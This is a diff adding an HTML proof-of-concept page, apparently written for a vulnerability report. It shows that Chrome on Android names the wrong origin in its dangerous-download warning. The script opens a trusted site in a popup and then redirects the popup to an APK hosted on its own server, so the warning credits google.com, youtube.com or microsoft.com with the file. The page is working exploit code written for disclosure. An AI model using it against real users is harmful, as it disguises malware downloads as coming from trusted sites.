@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title>Chrome Android Download Origin Spoofing PoC</title>
+</head>
+<body style="margin:0;font-family:-apple-system,sans-serif;background:#111;color:#eee;padding:20px">
+  <h2>Download Origin Spoofing PoC</h2>
+  <p style="color:#999;font-size:14px">Chrome Android displays wrong origin in dangerous file download warning dialog.<br>
+  Tap a button, allow popup, then observe the download warning dialog — it shows the trusted domain as the file source instead of this server.</p>
+
+  <button onclick="spoof('https://www.google.com')" style="padding:14px 24px;background:#e63946;color:#fff;border:none;border-radius:8px;font-size:16px;cursor:pointer;font-weight:600;display:block;margin-bottom:12px;width:100%;max-width:400px">
+    Spoof origin: google.com
+  </button>
+
+  <button onclick="spoof('https://www.youtube.com')" style="padding:14px 24px;background:#d62828;color:#fff;border:none;border-radius:8px;font-size:16px;cursor:pointer;font-weight:600;display:block;margin-bottom:12px;width:100%;max-width:400px">
+    Spoof origin: youtube.com
+  </button>
+
+  <button onclick="spoof('https://www.microsoft.com')" style="padding:14px 24px;background:#6a040f;color:#fff;border:none;border-radius:8px;font-size:16px;cursor:pointer;font-weight:600;display:block;width:100%;max-width:400px">
+    Spoof origin: microsoft.com
+  </button>
+
+  <p style="color:#666;font-size:12px;margin-top:20px">
+    <strong>Expected:</strong> Download dialog shows this server's origin.<br>
+    <strong>Actual:</strong> Download dialog shows the trusted domain (google.com / youtube.com / microsoft.com).<br>
+    <strong>Tested:</strong> Chrome Android 131.x stable. Not affected: Edge, Brave, Opera (all Android).
+  </p>
+
+  <script>
+    var APK = location.origin + '/test.apk';
+
+    function spoof(trustedUrl) {
+      var w = window.open(trustedUrl, '_blank');
+      if (!w) { alert('Please allow popups for this site and try again.'); return; }
+      setTimeout(function() {
+        try { w.location = APK; } catch(e) {}
+      }, 2000);
+    }
+  </script>
+</body>
+</html>
